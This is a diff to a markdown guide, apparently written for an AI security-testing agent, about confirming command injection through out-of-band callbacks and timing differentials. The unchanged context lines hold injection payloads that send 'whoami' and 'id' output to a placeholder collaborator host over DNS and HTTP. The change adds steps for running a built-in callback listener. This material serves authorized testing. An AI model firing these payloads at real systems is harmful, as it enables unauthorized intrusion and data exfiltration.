@@ -54,8 +54,10 @@ Error mentioning a binary → the input reached an exec call; the shell
 ; nslookup $(whoami).YOURCOLLABORATOR        # DNS exfil
 ; curl http://YOURCOLLABORATOR/$(id|base64)  # HTTP exfil
 ```
-No callback listener available → the timing proof below is the
-fallback, not a shrug.
+Use the built-in `oob` tool as the callback listener
+(`action=start` → embed `callback_url` + label → `action=poll`)
+when the target can route back to this host. No reachable listener
+→ the timing proof below is the fallback, not a shrug.
 
 **Timing differentials.** Baseline first (median of 5 clean requests),
 then `sleep 5` variants in each syntax the target's shell accepts.
